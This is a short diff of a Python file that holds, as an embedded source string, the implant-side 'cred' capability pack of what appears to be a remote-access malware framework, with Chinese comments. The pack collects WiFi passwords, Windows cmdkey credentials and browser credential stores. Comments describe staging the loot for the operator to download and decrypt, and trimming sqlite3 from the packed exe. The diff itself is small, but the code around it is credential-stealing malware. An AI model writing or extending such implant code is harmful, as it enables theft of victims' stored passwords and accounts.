@@ -1,9 +1,8 @@
 # -*- coding: utf-8 -*-
-"""能力包 cred 的植入体侧源码字符串（数据文件，由 plugins.py 引用）。"""
+"""cred 能力包：WiFi / cmdkey / 浏览器凭据。"""
 
-# ---------------------------------------------------------------- 凭据收集 --
 _PACK_CRED = r'''
-import os, subprocess, base64, shutil, tempfile, json
+import os, subprocess, base64, shutil, tempfile, json, glob, re
 # sqlite3 不在模块顶层 import：exe 形态下它被 --exclude-module 剔除以省 1.3MB，
 # 顶层 import 会让整个 cred 包在 exec() 阶段直接 ImportError 炸掉。
 # 改为 _browser 内部按需 import，拿不到就退化成「只导出文件」。
@@ -112,7 +111,6 @@ def _browser(ex, args, emit):
         found.append("    用 download %s 拉回本地解密；" % stage)
         found.append("    重新生成时去掉 --lite（默认即完整版，内置 sqlite3 可直接解析）。")
     emit(("\n".join(found) + "\n").encode())
-
 
 COMMANDS = {"wifi": _wifi, "cmdkey": _cmdkey, "browser": _browser}
 '''
